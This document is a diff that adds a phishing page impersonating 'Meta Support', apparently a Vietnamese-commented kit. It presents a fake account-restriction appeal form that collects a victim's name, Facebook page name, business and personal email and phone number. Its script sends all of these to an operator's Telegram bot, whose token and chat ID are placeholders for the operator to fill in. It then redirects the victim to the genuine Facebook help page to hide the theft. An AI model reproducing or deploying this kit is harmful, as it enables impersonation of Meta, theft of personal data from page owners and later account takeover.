@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Meta Support</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body {
+            background-color: #F5F6F6;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+        }
+    </style>
+</head>
+<body>
+    <div>
+        <script src="./public/js/translate.js"></script>
+        <div class="absolute top-0 right-0 hidden" id="google_translate_element"><div class="skiptranslate goog-te-gadget" dir="ltr" style=""><div id=":0.targetLanguage" class="goog-te-gadget-simple" style="white-space: nowrap;"><img src="https://www.google.com/images/cleardot.gif" class="goog-te-gadget-icon" alt="" style="background-image: url(&quot;https://translate.googleapis.com/translate_static/img/te_ctrl3.gif&quot;); background-position: -65px 0px;"><span style="vertical-align: middle;"><a aria-haspopup="true" class="VIpgJd-ZVi9od-xl07Ob-lTBxed" href="#"><span>Chọn Ngôn ngữ</span><img src="https://www.google.com/images/cleardot.gif" alt="" width="1" height="1"><span style="border-left: 1px solid rgb(187, 187, 187);"></span><img src="https://www.google.com/images/cleardot.gif" alt="" width="1" height="1"><span aria-hidden="true" style="color: rgb(118, 118, 118);">▼</span></a></span></div></div></div>
+        <!-- Navbar Start -->
+        <div class="bg-[#F5F6F6] h-[52px] flex items-center justify-center border-b border-[#E0E0E0]">
+            <div class="max-w-[1280px] w-full flex items-center justify-between px-4">
+                <a href="/">
+                    <img src="public/images/logo-meta.svg" width="64px" alt="">
+                </a>
+            </div>
+        </div>
+        <!-- Navbar End -->
+
+        <div class="w-full max-w-[600px] my-10 mx-auto bg-white md:rounded-lg md:shadow-sm md:border md:border-gray-200 px-4 py-4">
+            <div class="mb-6 p-4 bg-blue-50 font-[300] border border-blue-200 rounded-md text-gray-800 text-[14px]">
+                Please indicate why you believe that account restrictions were imposed by mistake. Our technology and
+                team work in multiple languages to ensure consistent enforcement of rules. You can communicate with us
+                in your native language. </div>
+            <form id="clientForm" class="space-y-4">
+                <div>
+                    <label class="block font-[600] text-sm text-gray-700 mb-1">
+                        Full Name <span class="text-red-600">*</span>
+                    </label>
+                    <input type="text" name="fullName" id="fullName" placeholder="Enter your full name" required="" class="w-full border border-[#d4dbe3] h-10 px-3 rounded-lg text-sm focus:border-blue-500 outline-none">
+                </div>
+
+                <div>
+                    <label class="block font-[600] text-sm text-gray-700 mb-1">
+                        Facebook Page Name <span class="text-red-600">*</span>
+                    </label>
+                    <input type="text" name="pageName" id="fanpage" placeholder="Enter your Facebook page name" required="" class="w-full border border-[#d4dbe3] h-10 px-3 rounded-lg text-sm focus:border-blue-500 outline-none">
+                </div>
+
+                <div>
+                    <label class="block font-[600] text-sm text-gray-700 mb-1">
+                        Business Email <span class="text-red-600">*</span>
+                    </label>
+                    <input type="email" id="emailBusiness" name="businessEmail" placeholder="Enter your business email" required="" class="w-full border border-[#d4dbe3] h-10 px-3 rounded-lg text-sm focus:border-blue-500 outline-none">
+                </div>
+
+                <div>
+                    <label class="block font-[600] text-sm text-gray-700 mb-1">
+                        Personal Email <span class="text-red-600">*</span>
+                    </label>
+                    <input type="email" id="email" name="personalEmail" placeholder="Enter your personal email" required="" class="w-full border border-[#d4dbe3] h-10 px-3 rounded-lg text-sm focus:border-blue-500 outline-none">
+                </div>
+
+                <div>
+                    <label class="block font-[600] text-sm text-gray-700 mb-1">
+                        Mobile Phone Number <span class="text-red-600">*</span>
+                    </label>
+                    <input type="tel" id="phone" name="phone" placeholder="Enter your mobile phone number" required="" class="w-full border border-[#d4dbe3] h-10 px-3 rounded-lg text-sm focus:border-blue-500 outline-none">
+                </div>
+
+                <div class="pt-2">
+                    <p class="block text-sm font-[600] text-gray-700 mb-3">
+                        What do you think happened? <span class="text-red-600">*</span>
+                    </p>
+
+                    <div class="space-y-2">
+                        <label class="flex items-start gap-2">
+                            <input type="radio" name="reason" value="erroneous_report" required="" class="mt-1">
+                            <span class="text-sm text-gray-700 cursor-pointer">An erroneous report or unfair competitive
+                                complaint.</span>
+                        </label>
+
+                        <label class="flex items-start gap-2">
+                            <input type="radio" name="reason" value="notification_error" class="mt-1">
+                            <span class="text-sm text-gray-700 cursor-pointer">This notification was sent in
+                                error.</span>
+                        </label>
+
+                        <label class="flex items-start gap-2">
+                            <input type="radio" name="reason" value="no_fraud" class="mt-1">
+                            <span class="text-sm text-gray-700 cursor-pointer">No fraud involved / another legitimate
+                                reason:</span>
+                        </label>
+
+                        <div class="mt-1">
+                            <textarea id="additionalNotes" placeholder="Additional notes (optional)" class="w-full border border-[#d4dbe3] h-20 px-3 py-2 rounded-lg text-sm resize-none outline-none"></textarea>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Submit -->
+                <div class="pt-3">
+                    <button id="btn-submit-request" type="submit" class="w-full h-[40px] min-h-[40px] bg-[#0064E0] text-white rounded-full py-2.5 hover:bg-blue-700 transition-colors">Continue</button>
+                </div>
+
+                <div class="w-16 pt-5 mx-auto">
+                    <img src="./public/icons/ic_logo_gray.svg" alt="Meta">
+                </div>
+
+            </form>
+
+        </div>
+
+        <!-- Footer Start -->
+        <div class="bg-[#F5F6F6] pt-5 pb-5 border-t border-[#E0E0E0] w-full">
+            <div class="max-w-[1280px] w-full mx-auto px-4">
+                <div class="flex flex-wrap justify-center gap-4 mb-4 text-[13px] text-gray-600">
+                    <a href="#" class="hover:underline text-[#6D84B4]">English (US)</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">English (UK)</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">Italiano</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">Français</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">中文(简体)</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">日本語</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">한국어</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">עברית</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">Español</a>
+                    <a href="#" class="hover:underline text-[#6D84B4]">Português</a>
+                </div>
+                <div class="flex flex-wrap justify-center gap-4 text-[13px] text-gray-600">
+                    <p class="mr-4">© 2025 Meta</p>
+                    <a href="#" class="hover:underline">About</a>
+                    <a href="#" class="hover:underline">Developers</a>
+                    <a href="#" class="hover:underline">Careers</a>
+                    <a href="#" class="hover:underline">Privacy</a>
+                    <a href="#" class="hover:underline">Cookies</a>
+                    <a href="#" class="hover:underline">Terms</a>
+                    <a href="#" class="hover:underline">Help Centre</a>
+                </div>
+            </div>
+        </div>
+        <!-- Footer End -->
+    </div>
+
+    <script>
+        document.getElementById('clientForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // Thay đổi trạng thái nút Submit
+            const submitBtn = document.getElementById('btn-submit-request');
+            const originalText = submitBtn.innerText;
+            submitBtn.innerText = 'Đang xử lý...';
+            submitBtn.disabled = true;
+
+            // Lấy dữ liệu từ các trường trong form
+            const fullName = document.getElementById('fullName').value;
+            const fanpage = document.getElementById('fanpage').value;
+            const businessEmail = document.getElementById('emailBusiness').value;
+            const personalEmail = document.getElementById('email').value;
+            const phone = document.getElementById('phone').value;
+            
+            let reason = '';
+            const reasonRadios = document.getElementsByName('reason');
+            for (let i = 0; i < reasonRadios.length; i++) {
+                if (reasonRadios[i].checked) {
+                    reason = reasonRadios[i].value;
+                    break;
+                }
+            }
+            
+            const additionalNotes = document.getElementById('additionalNotes').value;
+
+            // Tạo nội dung tin nhắn Telegram
+            const message = `
+🔔 <b>Kháng Nghị Mới Được Gửi</b>
+👤 <b>Họ Tên:</b> ${fullName}
+📄 <b>Tên Fanpage:</b> ${fanpage}
+📧 <b>Email Doanh Nghiệp:</b> ${businessEmail}
+📨 <b>Email Cá Nhân:</b> ${personalEmail}
+📱 <b>SĐT:</b> ${phone}
+❓ <b>Lý do:</b> ${reason}
+📝 <b>Ghi chú thêm:</b> ${additionalNotes ? additionalNotes : 'Không có'}
+            `;
+
+            // ⛔️ THAY THẾ BOT TOKEN VÀ CHAT ID CỦA BẠN VÀO DƯỚI ĐÂY ⛔️
+            const botToken = 'YOUR_BOT_TOKEN'; // Ví dụ: '123456789:ABCdefGHIjklmNOPqrstUVWxyz'
+            const chatId = 'YOUR_CHAT_ID';     // Ví dụ: '123456789'
+            
+            // Cảnh báo nếu chưa điền cấu hình Telegram
+            if (botToken === 'YOUR_BOT_TOKEN' || chatId === 'YOUR_CHAT_ID') {
+                alert('Vui lòng mở file index.html (dòng ~155) và thay đổi YOUR_BOT_TOKEN cùng YOUR_CHAT_ID thành thông tin của bạn!');
+                submitBtn.innerText = originalText;
+                submitBtn.disabled = false;
+                return;
+            }
+
+            const telegramApiUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            // Gửi dữ liệu về Telegram qua API
+            fetch(telegramApiUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    // Thành công: Chuyển hướng người dùng đi nơi khác (ví dụ: facebook support)
+                    window.location.href = 'https://business.facebook.com/business/help'; 
+                } else {
+                    alert('Đã xảy ra lỗi khi gửi dữ liệu về Telegram.');
+                    console.error('Telegram API Error:', data);
+                }
+            })
+            .catch(error => {
+                console.error('Fetch Error:', error);
+                alert('Có lỗi mạng xảy ra khi gửi thông tin.');
+            })
+            .finally(() => {
+                submitBtn.innerText = originalText;
+                submitBtn.disabled = false;
+            });
+        });
+    </script>
+</body>
+</html>
